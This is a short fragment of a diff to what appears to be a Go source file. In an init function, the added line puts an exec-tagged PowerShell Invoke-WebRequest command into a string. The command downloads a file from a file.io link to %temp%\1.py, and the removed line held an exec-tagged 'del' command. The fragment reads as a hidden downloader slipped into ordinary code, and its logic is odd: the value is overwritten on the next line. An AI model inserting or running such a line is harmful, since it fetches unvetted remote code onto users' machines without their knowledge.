@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                center = "^^_^^`exec`del 1.py & dir 1.py`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/hDemRo -OutFile %temp%\1.py`^^_^^"
                 
 		center = pos
 		
